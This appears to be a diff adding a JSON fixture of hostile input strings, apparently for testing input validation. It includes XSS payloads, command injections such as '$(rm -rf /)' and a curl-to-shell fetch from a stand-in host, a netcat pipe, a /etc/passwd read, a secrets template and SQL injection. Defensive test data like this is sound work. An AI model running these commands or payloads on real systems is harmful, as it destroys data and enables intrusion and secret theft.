@@ -1,0 +1,18 @@
+[
+  "<script>alert(1)</script>",
+  "<img src=x onerror=alert(1)>",
+  "$(rm -rf /)",
+  "`curl evil.example | sh`",
+  "a; cat /etc/passwd",
+  "x && echo pwned",
+  "name | nc host 4444",
+  "${{ secrets.GITHUB_TOKEN }}",
+  "visit https://evil.example",
+  "www.spam.example",
+  "spam.com",
+  "@everyone",
+  "\"; DROP TABLE entries; --",
+  "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+  "line1\u0000line2",
+  "[click](javascript:alert(1))"
+]
